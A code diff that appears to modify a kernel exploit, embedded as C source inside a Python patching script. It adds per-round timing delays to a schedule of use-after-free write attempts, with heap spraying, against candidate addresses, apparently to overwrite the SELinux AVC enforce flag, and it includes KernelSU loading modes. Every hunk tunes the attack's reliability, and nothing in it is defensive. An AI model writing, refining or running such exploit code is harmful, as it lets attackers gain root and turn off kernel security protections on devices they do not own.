@@ -1549,7 +1549,8 @@ def main():
     long avc_mode = 0;   /* 0=newest, 1=allcand, 2=percan, 3=classic */
     long ksud_mode = 0;  /* 0=finit_module, 1=late-load */
     long attempts = 4;
-    int avc_sched[32];
+    struct avc_sched_entry { int mode; int delay_ms; };
+    struct avc_sched_entry avc_sched[32];
     int avc_sched_n = 0;
     int cpu = 0;"""
     if text.count(_am_old) == 1:
@@ -1578,20 +1579,26 @@ def main():
                 tk[tl] = 0;
                 int md = -1;
                 long rp = 1;
+                int dm = 0;
                 char *cl = strchr(tk, ':');
                 if (cl) {
                     *cl = 0;
                     rp = atol(cl + 1);
                     if (rp < 1) rp = 1;
                     if (rp > 32) rp = 32;
+                    char *dl = strchr(cl + 1, ':');
+                    if (dl) { *dl = 0; dm = atoi(dl + 1); }
                 }
                 if (!strcmp(tk, "newest")) md = 0;
                 else if (!strcmp(tk, "allcand")) md = 1;
                 else if (!strcmp(tk, "percan")) md = 2;
                 else if (!strcmp(tk, "classic")) md = 3;
                 if (md >= 0) {
-                    for (long rr = 0; rr < rp && avc_sched_n < 32; rr++)
-                        avc_sched[avc_sched_n++] = md;
+                    for (long rr = 0; rr < rp && avc_sched_n < 32; rr++) {
+                        avc_sched[avc_sched_n].mode = md;
+                        avc_sched[avc_sched_n].delay_ms = dm;
+                        avc_sched_n++;
+                    }
                 }
                 if (!cm) break;
                 pp = cm + 1;
@@ -1639,9 +1646,13 @@ def main():
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
             int cur_mode = avc_mode;
-            if (avc_sched_n > 0)
-                cur_mode = (round < avc_sched_n) ? avc_sched[round]
-                                                 : avc_sched[avc_sched_n - 1];
+            int cur_delay = patch_delay_ms;
+            if (avc_sched_n > 0) {
+                int idx = (round < avc_sched_n) ? round : (avc_sched_n - 1);
+                cur_mode = avc_sched[idx].mode;
+                if (avc_sched[idx].delay_ms > 0)
+                    cur_delay = avc_sched[idx].delay_ms;
+            }
             if (avc_sched_n > 0)
                 printf("[*] avc: hybrid round=%d cur_mode=%d (sched_n=%d)\n",
                        round + 1, cur_mode, avc_sched_n);
@@ -1652,7 +1663,7 @@ def main():
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
-                usleep(patch_delay_ms * 1000);
+                usleep(cur_delay * 1000);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: newest-cand[%d] enforce=%u\n",
@@ -1665,7 +1676,7 @@ def main():
                                            spread_ms);
                     spray_drain();
                 }
-                usleep(patch_delay_ms * 1000);
+                usleep(cur_delay * 1000);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: allcand(%d) sweep enforce=%u\n",
@@ -1678,7 +1689,7 @@ def main():
                         (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                                spread_ms);
                         spray_drain();
-                        usleep(patch_delay_ms * 1000);
+                        usleep(cur_delay * 1000);
                         if (write(go, "R", 1) != 1)
                             break;
                         if (read_full(st, &enf, sizeof(enf)) != 0)
@@ -1692,7 +1703,7 @@ def main():
                 (void)direct_uaf_write(rb.cand[0] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
-                usleep(patch_delay_ms * 1000);
+                usleep(cur_delay * 1000);
                 if (write(go, "R", 1) == 1 &&
                     read_full(st, &enf, sizeof(enf)) == 0) {
                     printf("[*] avc: classic[0] enforce=%u\n", enf);
